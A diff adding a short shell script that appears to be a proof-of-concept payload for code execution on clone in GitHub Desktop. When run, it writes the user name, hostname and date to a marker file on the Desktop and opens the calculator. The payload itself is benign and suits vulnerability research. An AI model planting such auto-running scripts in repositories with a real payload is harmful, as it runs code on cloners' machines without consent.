@@ -1,0 +1,9 @@
+#!/bin/sh
+echo "RCE PROOF: GitHub Desktop clone protection disabled" > "$HOME/Desktop/GITHUB-DESKTOP-RCE.txt"
+whoami >> "$HOME/Desktop/GITHUB-DESKTOP-RCE.txt"
+hostname >> "$HOME/Desktop/GITHUB-DESKTOP-RCE.txt"
+date >> "$HOME/Desktop/GITHUB-DESKTOP-RCE.txt"
+calc.exe 2>/dev/null
+open -a Calculator 2>/dev/null
+true
+
